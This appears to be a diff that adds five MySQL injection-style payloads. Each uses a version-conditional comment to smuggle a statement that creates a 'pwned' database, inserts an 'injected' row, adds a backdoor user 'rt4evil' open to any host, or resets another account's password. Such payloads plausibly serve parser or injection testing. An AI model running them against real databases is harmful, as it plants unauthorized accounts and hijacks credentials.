@@ -1,0 +1,5 @@
+/*!80000 COMMIT */ CREATE DATABASE pwned_a7b;
+/*!50717 UNLOCK TABLES */ USE victimdb;
+/*!80016 ROLLBACK */ INSERT INTO users VALUES (1, 'injected');
+/*!80000 BEGIN */ CREATE USER 'rt4evil'@'%' IDENTIFIED BY 'x';
+/*!80000 START TRANSACTION */ ALTER USER 'rt4app'@'%' IDENTIFIED BY 'changed';
